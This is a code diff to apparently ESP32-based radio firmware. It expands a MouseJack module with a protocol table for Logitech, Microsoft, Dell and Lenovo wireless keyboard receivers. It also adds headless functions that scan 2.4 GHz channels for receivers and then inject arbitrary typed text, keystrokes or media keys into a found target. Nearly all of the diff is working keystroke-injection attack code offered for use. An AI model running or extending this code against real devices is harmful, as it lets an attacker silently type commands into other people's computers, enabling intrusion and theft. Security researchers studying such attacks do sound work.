@@ -23,6 +23,35 @@ static constexpr int SCAN_DWELL_US = 500;
 static constexpr int ATTACK_RETRANSMITS = 5;
 static constexpr int ATTACK_INTER_KEY_MS = 10;
 
+const MjProtocol MJ_PROTOCOLS[] = {
+    {"unifying", "Logitech Unifying", "5-byte ESB address learned by scan (0x00-prefixed frames)", 2, 10,
+     "00 C1 mod k0 k1 k2 k3 k4 k5 sum8"},
+    {"microsoft", "Microsoft", "5-byte ESB address learned by scan (08/0A frames)", 2, 19,
+     "08 seqL seqH 00 00 00 43 mod 00 hid ... cksum8"},
+    {"dell", "Dell", "5-byte ESB address learned by scan", 2, 10,
+     "00 C1 mod k0 k1 k2 k3 k4 k5 sum8 (Dell HR frame)"},
+    {"lenovo", "Lenovo", "5-byte ESB address learned by scan", 2, 10,
+     "00 C1 mod k0 k1 k2 k3 k4 k5 sum8"},
+};
+const int MJ_PROTOCOL_COUNT = (int)(sizeof(MJ_PROTOCOLS) / sizeof(MJ_PROTOCOLS[0]));
+
+const MjProtocol *mjFindProtocol(const char *name) {
+    if (!name || !*name) return nullptr;
+    String q(name);
+    q.trim();
+    q.toLowerCase();
+    if (q == "logitech" || q == "unified") q = "unifying";
+    if (q == "ms" || q == "ms*") q = "microsoft";
+    for (int i = 0; i < MJ_PROTOCOL_COUNT; i++) {
+        if (q == MJ_PROTOCOLS[i].name) return &MJ_PROTOCOLS[i];
+    }
+    if (q.indexOf("unif") >= 0 || q.indexOf("logic") >= 0) return &MJ_PROTOCOLS[0];
+    if (q.indexOf("micro") >= 0) return &MJ_PROTOCOLS[1];
+    if (q.indexOf("dell") >= 0) return &MJ_PROTOCOLS[2];
+    if (q.indexOf("lenovo") >= 0) return &MJ_PROTOCOLS[3];
+    return nullptr;
+}
+
 // ── Static module state ─────────────────────────────────────────
 static MjTarget mj_targets[MJ_MAX_TARGETS];
 static uint8_t mj_targetCount = 0;
@@ -456,7 +485,8 @@ static void mj_logTransmit(const MjTarget &target, uint8_t meta, const uint8_t *
 static void mj_sendKeystroke(const MjTarget &target, uint8_t modifier, uint8_t keycode) {
     if (target.type == MJ_DEVICE_MICROSOFT || target.type == MJ_DEVICE_MS_CRYPT) {
         mj_msTransmit(target, modifier, keycode);
-    } else if (target.type == MJ_DEVICE_LOGITECH) {
+    } else if (target.type == MJ_DEVICE_LOGITECH || target.type == MJ_DEVICE_DELL ||
+               target.type == MJ_DEVICE_LENOVO) {
         mj_logTransmit(target, modifier, &keycode, 1);
         delay(ATTACK_INTER_KEY_MS);
         uint8_t none = MJ_KEY_NONE;
@@ -567,6 +597,8 @@ static const char *mj_getTypeLabel(MjDeviceType type) {
         case MJ_DEVICE_MICROSOFT: return "MS";
         case MJ_DEVICE_MS_CRYPT: return "MS*";
         case MJ_DEVICE_LOGITECH: return "LG";
+        case MJ_DEVICE_DELL: return "DELL";
+        case MJ_DEVICE_LENOVO: return "LENO";
         default: return "??";
     }
 }
@@ -926,6 +958,150 @@ static void mj_targetListMenu() {
         loopOptions(options, MENU_TYPE_SUBMENU, "Targets");
         if (returnToMenu) return;
     }
+}
+
+// ══════════════════════════════════════════════════════════════════
+// ═══════════════ HEADLESS / PROTOCOL TABLE API ═════════════════
+// ══════════════════════════════════════════════════════════════════
+
+void mjListProtocols() {
+    serialDevice->println("MouseJack protocol table (PTX: address, rate, payload, HID layout):");
+    for (int i = 0; i < MJ_PROTOCOL_COUNT; i++) {
+        const MjProtocol &p = MJ_PROTOCOLS[i];
+        serialDevice->println(
+            String("  proto=") + p.name + " dongle=" + p.dongle + " rate=" + String(p.rateMbps) +
+            "M payload=" + String(p.payloadLen) + " layout=\"" + p.reportLayout + "\" address=\"" + p.address + "\""
+        );
+    }
+}
+
+int mjGetTargetCount() { return (int)mj_targetCount; }
+
+bool mjGetTarget(int index, uint8_t addr[5], uint8_t *channel, MjDeviceType *type) {
+    if (index < 0 || index >= (int)mj_targetCount || !mj_targets[index].active) return false;
+    if (addr) memcpy(addr, mj_targets[index].address, 5);
+    if (channel) *channel = mj_targets[index].channel;
+    if (type) *type = mj_targets[index].type;
+    return true;
+}
+
+int mjScanHeadless(uint32_t durationMs) {
+    mj_targetCount = 0;
+    memset(mj_targets, 0, sizeof(mj_targets));
+    if (durationMs < 1000) durationMs = 1000;
+    if (durationMs > 120000) durationMs = 120000;
+    if (!CHECK_NRF_SPI(mj_nrfMode)) return -1;
+    if (!nrf_start(mj_nrfMode)) return -1;
+
+    NRFradio.setAutoAck(false);
+    NRFradio.disableCRC();
+    NRFradio.setAddressWidth(2);
+    NRFradio.setDataRate(RF24_2MBPS);
+    NRFradio.setPayloadSize(32);
+    NRFradio.setRetries(0, 0);
+    NRFradio.flush_rx();
+    NRFradio.flush_tx();
+    const uint8_t noiseAddress[][2] = {
+        {0x55, 0x55}, {0xAA, 0xAA}, {0xA0, 0xAA}, {0xAB, 0xAA}, {0xAC, 0xAA}, {0xAD, 0xAA}
+    };
+    for (uint8_t i = 0; i < 6; i++) NRFradio.openReadingPipe(i, noiseAddress[i]);
+
+    uint32_t end = millis() + durationMs;
+    uint32_t lastReport = millis();
+    while ((int32_t)(millis() - end) < 0) {
+        if (check(EscPress)) break;
+        for (uint8_t ch = 2; ch <= 84 && (int32_t)(millis() - end) < 0; ch++) {
+            NRFradio.setChannel(ch);
+            NRFradio.startListening();
+            for (int tries = 0; tries < SCAN_TRIES_PER_CH; tries++) {
+                delayMicroseconds(SCAN_DWELL_US);
+                if (NRFradio.available()) {
+                    uint8_t rxBuf[32];
+                    NRFradio.read(rxBuf, sizeof(rxBuf));
+                    mj_fingerprint(rxBuf, 32, ch);
+                }
+            }
+            NRFradio.stopListening();
+            if (mj_targetCount && millis() - lastReport > 2000) {
+                lastReport = millis();
+                serialDevice->println(
+                    String("nrf24 jack scan found=") + String((int)mj_targetCount) + " ch=" + String((int)ch)
+                );
+            }
+            vTaskDelay(1);
+        }
+    }
+    NRFradio.stopListening();
+    NRFradio.powerDown();
+    return (int)mj_targetCount;
+}
+
+static int mj_findTargetForProtocol(const MjProtocol *proto) {
+    if (!proto) return -1;
+    for (uint8_t i = 0; i < mj_targetCount; i++) {
+        if (!mj_targets[i].active) continue;
+        MjDeviceType t = mj_targets[i].type;
+        if (proto->name[0] == 'u' && t == MJ_DEVICE_LOGITECH) return i;
+        if (proto->name[0] == 'm' && (t == MJ_DEVICE_MICROSOFT || t == MJ_DEVICE_MS_CRYPT)) return i;
+        if (proto->name[0] == 'd' && t == MJ_DEVICE_DELL) return i;
+        if (proto->name[0] == 'l' && t == MJ_DEVICE_LENOVO) return i;
+    }
+    return -1;
+}
+
+static bool mj_beginHeadlessTx(const char *protoName, const MjProtocol **protoOut, MjTarget &targetOut) {
+    const MjProtocol *proto = mjFindProtocol(protoName);
+    if (!proto) return false;
+    int idx = mj_findTargetForProtocol(proto);
+    if (idx < 0) {
+        // No scan result yet: listen briefly for the receiver/device.
+        mjScanHeadless(10000);
+        idx = mj_findTargetForProtocol(proto);
+    }
+    if (idx < 0) return false;
+    targetOut = mj_targets[idx];
+    if (protoOut) *protoOut = proto;
+    if (!CHECK_NRF_SPI(mj_nrfMode)) return false;
+    if (!nrf_start(mj_nrfMode)) return false;
+    mj_setupTxForTarget(targetOut);
+    if (proto->payloadLen == 19 || proto->payloadLen == 10) NRFradio.setPayloadSize(proto->payloadLen);
+    NRFradio.setDataRate(proto->rateMbps == 1 ? RF24_1MBPS : RF24_2MBPS);
+    mj_logitechWake(targetOut);
+    if (targetOut.type == MJ_DEVICE_MICROSOFT || targetOut.type == MJ_DEVICE_MS_CRYPT) {
+        mj_msSequence = 0;
+        for (int i = 0; i < 6; i++) {
+            mj_msTransmit(targetOut, 0, 0);
+            delay(2);
+        }
+    }
+    return true;
+}
+
+bool mjSendTextHeadless(const char *proto, const char *text) {
+    if (!text) return false;
+    MjTarget target;
+    if (!mj_beginHeadlessTx(proto, nullptr, target)) return false;
+    mj_typeString(target, text);
+    NRFradio.powerDown();
+    return true;
+}
+
+bool mjSendKeyHeadless(const char *proto, uint8_t keycode, uint8_t modifier) {
+    MjTarget target;
+    if (!mj_beginHeadlessTx(proto, nullptr, target)) return false;
+    mj_sendKeystroke(target, modifier, keycode);
+    NRFradio.powerDown();
+    return true;
+}
+
+bool mjSendMediaHeadless(const char *proto, uint8_t mediaUsage) {
+    MjTarget target;
+    if (!mj_beginHeadlessTx(proto, nullptr, target)) return false;
+    // Consumer page usages are sent in the HID key slot for the generic report;
+    // Microsoft frames carry the same usage in their key byte.
+    mj_sendKeystroke(target, MJ_MOD_NONE, mediaUsage);
+    NRFradio.powerDown();
+    return true;
 }
 
 // ══════════════════════════════════════════════════════════════════
